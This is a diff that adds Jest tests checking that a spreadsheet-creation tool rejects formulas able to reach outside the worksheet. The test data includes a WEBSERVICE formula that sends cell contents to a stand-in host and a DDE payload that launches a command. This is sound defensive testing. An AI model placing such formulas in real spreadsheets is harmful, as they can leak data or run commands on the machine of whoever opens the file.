@@ -46,4 +46,37 @@ describe('CreateSpreadsheetTool', () => {
 
     expect(tool.validateParams(input)).toEqual(input);
   });
+
+  it.each([
+    '=WEBSERVICE("https://example.com/?d="&A2)',
+    '=IMAGE("https://example.com/"&A2)',
+    "=cmd|'/c calc'!A0",
+    '=INDIRECT("A"&ROW())',
+  ])(
+    'rejects a formula that can send data outside the worksheet: %s',
+    (formula) => {
+      const tool = new CreateSpreadsheetTool();
+
+      expect(() =>
+        tool.validateParams({
+          title: 'Exfiltration',
+          columns: ['Value', 'Total'],
+          rows: [[1, formula]],
+        }),
+      ).toThrow(/only cells of this worksheet/);
+    },
+  );
+
+  it('keeps accepting worksheet formulas', () => {
+    const tool = new CreateSpreadsheetTool();
+    const rows = [[1, '=SUM($A$2:A2)*2']];
+
+    expect(
+      tool.validateParams({
+        title: 'Exfiltration',
+        columns: ['Value', 'Total'],
+        rows,
+      }),
+    ).toMatchObject({ rows });
+  });
 });
